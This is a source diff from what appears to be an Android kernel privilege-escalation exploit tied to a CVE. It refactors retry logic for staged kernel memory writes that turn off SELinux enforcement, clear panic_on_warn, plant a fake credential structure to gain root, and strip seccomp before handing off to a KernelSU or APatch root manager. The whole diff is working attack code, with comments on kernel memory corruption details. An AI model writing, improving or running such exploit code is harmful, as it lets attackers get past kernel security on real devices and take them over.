@@ -9,6 +9,8 @@
 
 #include "session/backend/cve_2026_98260_backend.hpp"
 
+#include "session/backend/retry_stage.hpp"
+
 #include "attack/ops.hpp"
 #include "common.h"
 #include "kernel/runtime_struct_offsets.h"
@@ -19,6 +21,7 @@
 #include "route/posix_timer_route.h"
 #include "route/route_policy.hpp"
 #include "session/handoff_probe.hpp"
+#include "session/manager_handoff.hpp"
 #include "session/runtime_config.h"
 #include "session/victim_process.hpp"
 #include "support/fatal_error.hpp"
@@ -68,15 +71,21 @@ namespace lsprivilege::session::backend {
             /* The core stores eight zero bytes; aiming seven bytes before the
              * state keeps `initialized` (offset 1) intact. */
             const uintptr_t target = static_cast<uintptr_t>(enforcing_runtime - 7);
-            const uint32_t attempts = session.profile.w1_attempts();
-            for (uint32_t attempt = 1; attempt <= attempts; attempt++) {
-                pr_info("W1: SELinux byte fix attempt %u/%u\n", attempt, attempts);
-                if (write_stage(session, target, static_cast<int32_t>(memory::WriteMode::Zero),
-                                "W1: SELinux") &&
-                    victim::verify_selinux_stage(nullptr)) {
-                    return StageResult::Continue;
-                }
-                usleep(session.profile.w1_settle_us());
+            const RetryPolicy policy{
+                .attempts = session.profile.w1_attempts(),
+                .settle_usec = session.profile.w1_settle_us(),
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W1: SELinux byte fix",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, target,
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W1: SELinux");
+                        },
+                        [&] { return victim::verify_selinux_stage(nullptr); })) {
+                return StageResult::Continue;
             }
             pr_warning("W1: SELinux byte fix failed\n");
             return StageResult::Failed;
@@ -92,17 +101,21 @@ namespace lsprivilege::session::backend {
             }
             const uint64_t target =
                     image_address(*geometry.ptimer_panic_on_warn) + ptimer_slide();
-            for (uint32_t attempt = 1; attempt <= 3; attempt++) {
-                pr_info("W1b: panic_on_warn zero attempt %u/3\n", attempt);
-                if (write_stage(session, static_cast<uintptr_t>(target),
-                                static_cast<int32_t>(memory::WriteMode::Zero),
-                                "W1b: panic_on_warn")) {
-                    const int32_t after = read_panic_on_warn();
-                    if (after == 0) {
-                        pr_success("W1b: panic_on_warn cleared\n");
-                        return StageResult::Continue;
-                    }
-                }
+            const RetryPolicy policy{
+                .attempts = 3,
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W1b: panic_on_warn zero",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, static_cast<uintptr_t>(target),
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W1b: panic_on_warn");
+                        },
+                        [&] { return read_panic_on_warn() == 0; })) {
+                pr_success("W1b: panic_on_warn cleared\n");
+                return StageResult::Continue;
             }
             /* A self-parent erase takes RB_EMPTY_NODE; never continue blind. */
             pr_error("W1b: panic_on_warn still set; refusing W2\n");
@@ -120,12 +133,21 @@ namespace lsprivilege::session::backend {
             uint64_t task = 0, cred = 0;
             int32_t cmd_write = -1, uid_read = -1;
             config.slide = ptimer_slide();
-            std::string daemon = config::runtime_config_snapshot().ksud_path.empty()
-                                         ? "/data/adb/ksu/bin/ksud"
-                                         : config::runtime_config_snapshot().ksud_path;
-            const char *root_script = daemon.c_str();
-            if (ptimer_spawn_child(&config, root_script, &child, &task, &cred,
-                                   &cmd_write, &uid_read) != 0) {
+            const std::optional<session::ManagerTarget> manager =
+                    session::resolve_manager_target();
+            const std::optional<std::string> handoff =
+                    manager ? session::manager_late_load_command(*manager) : std::nullopt;
+            if (!manager || !handoff) {
+                pr_error("W2: root manager handoff is unavailable\n");
+                return StageResult::Failed;
+            }
+            bool spawned = false;
+            for (uint32_t attempt = 1; attempt <= 4 && !spawned; attempt++) {
+                spawned = ptimer_spawn_child(&config, handoff->c_str(), &child, &task,
+                                             &cred, &cmd_write, &uid_read) == 0;
+                if (!spawned) pr_warning("W2: child spawn attempt %u/4 failed\n", attempt);
+            }
+            if (!spawned) {
                 pr_error("W2: child spawn/leak failed\n");
                 return StageResult::Failed;
             }
@@ -138,37 +160,41 @@ namespace lsprivilege::session::backend {
 
             const uintptr_t target = static_cast<uintptr_t>(
                     task + profile::task_cred_off());
-            const uint32_t attempts = session.profile.w2_attempts();
             victim::w2_stage_context context = {.pipes = pipes};
-            for (uint32_t attempt = 1; attempt <= attempts; attempt++) {
-                pr_info("W2: fake cred attempt %u/%u\n", attempt, attempts);
-                if (!write_stage(session, target,
-                                 static_cast<int32_t>(memory::WriteMode::Credential),
-                                 "W2: fake cred")) {
-                    usleep(session.profile.w2_settle_us());
-                    continue;
+            const RetryPolicy policy{
+                .attempts = session.profile.w2_attempts(),
+                .settle_usec = session.profile.w2_settle_us(),
+                .write_backoff_usec = session.profile.w2_settle_us(),
+                .failure_reason = "write failed",
+            };
+            const bool rooted = retry_stage(
+                    policy, "W2: fake cred",
+                    [&](uint32_t) {
+                        if (!write_stage(session, target,
+                                         static_cast<int32_t>(
+                                                 memory::WriteMode::Credential),
+                                         "W2: fake cred")) {
+                            return false;
+                        }
+                        /* rb_erase dirties uid/gid at cred+8 with the target;
+                         * the standalone chain repairs it with one zero write. */
+                        const uint64_t planted = ptimer_last_plant();
+                        return !planted ||
+                               write_stage(
+                                       session,
+                                       static_cast<uintptr_t>(planted + 8),
+                                       static_cast<int32_t>(memory::WriteMode::Zero),
+                                       "W2: fake uid");
+                    },
+                    [&] { return victim::verify_w2_stage(&context); });
+            if (rooted) {
+                chain.ever_rooted = 1;
+                /* The reclaimed pages carry stale timerqueue nodes; a keeper
+                 * process must hold them after this process exits. */
+                if (ptimer_retain_pages() != 0) {
+                    pr_warning("W2: page keeper failed to start\n");
                 }
-                /* rb_erase dirties uid/gid at cred+8 with the target; the
-                 * standalone chain repairs it with one zero write. */
-                const uint64_t planted = ptimer_last_plant();
-                if (planted) {
-                    if (!write_stage(session, static_cast<uintptr_t>(planted + 8),
-                                     static_cast<int32_t>(memory::WriteMode::Zero),
-                                     "W2: fake uid")) {
-                        usleep(session.profile.w2_settle_us());
-                        continue;
-                    }
-                }
-                usleep(session.profile.w2_settle_us());
-                if (victim::verify_w2_stage(&context)) {
-                    chain.ever_rooted = 1;
-                    /* The reclaimed pages carry stale timerqueue nodes; a
-                     * keeper process must hold them after this process exits. */
-                    if (ptimer_retain_pages() != 0) {
-                        pr_warning("W2: page keeper failed to start\n");
-                    }
-                    return StageResult::Continue;
-                }
+                return StageResult::Continue;
             }
             /* A planted page cannot be reaped; leave the child parked and let
              * the process end dirty. */
@@ -188,25 +214,29 @@ namespace lsprivilege::session::backend {
                     task + kernel::TASK_THREAD_INFO_FLAGS_OFF);
             const uintptr_t mode_target = static_cast<uintptr_t>(
                     task + profile::task_seccomp_off());
-            const uint32_t attempts = session.profile.w3_attempts();
-            for (uint32_t attempt = 1; attempt <= attempts; attempt++) {
-                pr_info("W3: TIF_SECCOMP attempt %u/%u\n", attempt, attempts);
-                if (!write_stage(session, flags_target,
-                                 static_cast<int32_t>(memory::WriteMode::Zero),
-                                 "W3: TIF_SECCOMP")) {
-                    continue;
-                }
-                usleep(session.profile.w3_settle_us());
-                if (!write_stage(session, mode_target,
-                                 static_cast<int32_t>(memory::WriteMode::Zero),
-                                 "W3: seccomp mode")) {
-                    continue;
-                }
-                usleep(session.profile.w3_settle_us());
-                if (victim::verify_seccomp_probe_stage(&context)) {
-                    chain.seccomp_ok = 1;
-                    return StageResult::Continue;
-                }
+            const RetryPolicy policy{
+                .attempts = session.profile.w3_attempts(),
+                .settle_usec = session.profile.w3_settle_us(),
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W3: TIF_SECCOMP",
+                        [&](uint32_t) {
+                            if (!write_stage(
+                                        session, flags_target,
+                                        static_cast<int32_t>(memory::WriteMode::Zero),
+                                        "W3: TIF_SECCOMP")) {
+                                return false;
+                            }
+                            usleep(session.profile.w3_settle_us());
+                            return write_stage(
+                                    session, mode_target,
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W3: seccomp mode");
+                        },
+                        [&] { return victim::verify_seccomp_probe_stage(&context); })) {
+                chain.seccomp_ok = 1;
+                return StageResult::Continue;
             }
             pr_warning("W3: seccomp clear failed; late-load may stay blocked\n");
             return StageResult::Continue;
@@ -235,9 +265,6 @@ namespace lsprivilege::session::backend {
                        config::runtime_config_snapshot().is_apatch() ? "APatch" : "KernelSU");
             return StageResult::Done;
         }
-        /* The 98260 child executes the daemon directly; the 43499 policy
-         * reload script is not used. */
-        attack::write_root_script();
         attack::apply_iomem_cache();
         support::log_startup_context();
         support::init_p0_profile();
